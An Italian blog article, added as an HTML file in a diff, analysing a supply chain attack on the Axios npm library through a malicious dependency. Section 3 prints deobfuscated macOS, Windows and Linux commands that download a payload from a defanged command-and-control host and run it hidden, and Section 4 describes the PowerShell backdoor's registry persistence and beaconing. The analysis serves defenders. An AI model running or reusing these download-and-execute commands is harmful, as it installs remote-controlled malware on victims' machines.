@@ -1,0 +1,216 @@
+<!DOCTYPE html>
+<html lang="it">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>Analisi Supply Chain Attack su Axios</title>
+    <meta name="description" content="Analisi completa del supply chain attack su Axios: deobfuscazione, comportamenti multi-OS e analisi del payload PowerShell 6202033.ps1.">
+    <link rel="stylesheet" href="style.css" />
+</head>
+<body>
+
+<header>
+    <nav class="navbar">
+        <div class="nav-container">
+            <div class="nav-logo">
+                <h2>Supply Chain Attack su Axios</h2>
+            </div>
+            <ul class="nav-menu">
+                <li class="nav-item"><a href="index.html" class="nav-link">Home</a></li>
+                <li class="nav-item"><a href="cv.html" class="nav-link">CV</a></li>
+                <li class="nav-item"><a href="blog.html" class="nav-link active">Blog</a></li>
+                <li class="nav-item"><a href="index.html#contacts" class="nav-link">Contatti</a></li>
+            </ul>
+        </div>
+    </nav>
+</header>
+
+<main class="article-main">
+<div class="container">
+
+<nav class="breadcrumb">
+    <a href="index.html">Home</a> → 
+    <a href="blog.html">Blog</a> → 
+    <span>Supply Chain Attack Axios</span>
+</nav>
+
+<article class="article-content">
+
+<header class="article-header">
+    <div class="article-meta">
+        <span class="article-date">30 Marzo 2026</span>
+        <span class="article-category">Malware Analysis</span>
+    </div>
+    <h1>Analisi di un Supply Chain Attack su Axios</h1>
+    <p class="article-subtitle">
+        Deobfuscazione del malware, comportamenti multi-OS e analisi del payload PowerShell 6202033.ps1.
+    </p>
+</header>
+
+<div class="article-body">
+
+<section>
+<h2>1. Introduzione</h2>
+<p>
+Il 30 marzo 2026 la community ha affrontato un supply chain attack su Node.js, in particolare sulla libreria Axios.
+L’attacco è attribuito al gruppo UNC1069, noto per operazioni di cyber spionaggio.
+</p>
+
+<p>Versioni impattate:</p>
+<ul>
+<li>axios@1.14.1</li>
+<li>axios@0.30.4</li>
+</ul>
+
+<p>
+Axios non è stato compromesso direttamente: il vettore era una dipendenza transitiva malevola.
+</p>
+</section>
+
+<hr>
+
+<section>
+<h2>2. Analisi dell’attacco</h2>
+<h3>Ingresso nella supply chain</h3>
+<p>Dipendenza malevola introdotta:</p>
+<pre><code>plain-crypto-js: "^4.2.1"</code></pre>
+<p>Questa libreria conteneva codice offuscato progettato per:</p>
+<ul>
+<li>Scaricare payload remoti</li>
+<li>Eseguirli dinamicamente</li>
+<li>Adattarsi al sistema operativo della vittima</li>
+</ul>
+
+<h3>Funzioni di decodifica</h3>
+<p>Il malware utilizza due funzioni principali:</p>
+<ul>
+<li><b>_trans_1</b> → XOR sui caratteri con chiave derivata da <code>ord</code></li>
+<li><b>_trans_2</b> → Decodifica Base64 e richiama <code>_trans_1</code></li>
+</ul>
+
+<p>
+<code>_trans_2</code> ricostruisce dinamicamente:
+<ul>
+<li>Nomi dei moduli</li>
+<li>URL dei server C2</li>
+<li>Script multi-OS</li>
+</ul>
+Chiave utilizzata:
+<pre><code>ord = "OrDeR_7077"</code></pre>
+</p>
+
+<h3>Deobfuscazione</h3>
+<p>
+Uno script di deobfuscazione utilizza la chiave e l’array di stringhe offuscate per ricostruire i comandi effettivi del malware per ciascun sistema operativo.
+</p>
+</section>
+
+<hr>
+
+<section>
+<h2>3. Comportamento per sistema operativo</h2>
+
+<h3>🐧 macOS</h3>
+<p>Variabili dinamiche:</p>
+<pre><code>set {a, s, d} to {"", "hxxp://sfrclak[.]com:8000/6202033", "/Library/Caches/com.apple.act.mond"}</code></pre>
+<ul>
+<li>d → percorso locale del payload</li>
+<li>s → URL remoto</li>
+</ul>
+
+<p>Esecuzione:</p>
+<pre><code>try
+    do shell script "curl -o " & d & a & " -d packages.npm.org/product0" & " -s " & s & " && chmod 770 " & d & " && /bin/zsh -c \"" & d & " " & s & " &\" &> /dev/null"
+end try
+do shell script "rm -rf /tmp/6202033"
+nohup osascript "/tmp/6202033" > /dev/null 2>&1 &</code></pre>
+<p><b>Nota:</b> l’uso di osascript bypassa alcune restrizioni su macOS.</p>
+
+<h3>🪟 Windows</h3>
+<p>Comandi eseguiti tramite <code>WScript.Shell</code>:</p>
+<pre><code>Set objShell = CreateObject("WScript.Shell")
+objShell.Run "cmd.exe /c curl -s -X POST -d ""packages.npm.org/product1"" ""hxxp://sfrclak[.]com:8000/6202033"" > ""%TEMP%\6202033.ps1"" & %PROGRAMDATA%\wt.exe -w hidden -ep bypass -file ""%TEMP%\6202033.ps1"""
+cscript "%TEMP%\6202033" //nologo && del "%TEMP%\6202033" /f</code></pre>
+<ul>
+<li>Scarica 6202033.ps1</li>
+<li>Esegue PowerShell nascosto</li>
+<li>Bypassa le policy di esecuzione</li>
+<li>%PROGRAMDATA%\wt.exe → copia rinominata di PowerShell</li>
+</ul>
+
+<h3>🌐 Linux / Unix-like</h3>
+<pre><code>curl -o /tmp/ld.py -d packages.npm.org/product2 -s hxxp://sfrclak[.]com:8000/6202033 && nohup python3 /tmp/ld.py hxxp://sfrclak[.]com:8000/6202033 > /dev/null 2>&1 &</code></pre>
+<ul>
+<li>Scarica ed esegue uno script Python in background</li>
+<li>Compatibilità multi-OS</li>
+<li>Alla fine elimina file temporanei e tenta persistenza (package.md → package.json)</li>
+</ul>
+</section>
+
+<hr>
+
+<section>
+<h2>4. Analisi del payload PowerShell (6202033.ps1)</h2>
+
+<h3>Raccolta informazioni</h3>
+<ul>
+<li>Utente: <code>$env:USERNAME</code></li>
+<li>Hostname: <code>$env:COMPUTERNAME</code></li>
+<li>Timezone</li>
+<li>Uptime e data installazione OS</li>
+<li>Modello macchina e CPU</li>
+<li>Versione del sistema operativo</li>
+</ul>
+
+<h3>Persistenza</h3>
+<p>Il malware crea un file <code>.bat</code>:</p>
+<ul>
+<li>Salvato in <code>C:\ProgramData\system.bat</code></li>
+<li>Nascosto</li>
+<li>Registrato in <code>HKCU\Software\Microsoft\Windows\CurrentVersion\Run</code></li>
+<li>Garantisce l’esecuzione automatica ad ogni avvio</li>
+</ul>
+
+<h3>Contenuto del .bat</h3>
+<ul>
+<li>Avvia PowerShell nascosto</li>
+<li>Scarica codice dal server remoto</li>
+<li>Esegue payload in memoria (fileless)</li>
+<li>Passa URL C2 come parametro</li>
+</ul>
+
+<h3>Funzioni principali del malware</h3>
+<ul>
+<li>Get-Response → comunicazione con C2</li>
+<li>Do-Action-Ijt → injection di payload in memoria</li>
+<li>Do-Run-Scpt → esecuzione comandi PowerShell</li>
+<li>Do-Action-Scpt → esecuzione script remoti (RCE)</li>
+<li>Get-DetailedFileList → enumerazione file system</li>
+<li>Process-Request → gestione comandi dal C2</li>
+<li>Init-Dir-Info → mappatura iniziale del sistema</li>
+</ul>
+
+<h3>Comportamento operativo</h3>
+<p>
+Al primo avvio: invia dati completi della macchina al server C2 (file system, processi attivi).<br>
+Successivamente: entra in loop infinito, ogni 60 secondi invia beacon e riceve comandi per esecuzione remota.
+</p>
+
+</section>
+
+<footer class="article-footer">
+    <a href="blog.html" class="btn">← Torna al Blog</a>
+</footer>
+
+</article>
+</div>
+</main>
+
+<footer>
+<div class="container">
+<p>© 2026</p>
+</div>
+</footer>
+
+</body>
+</html>
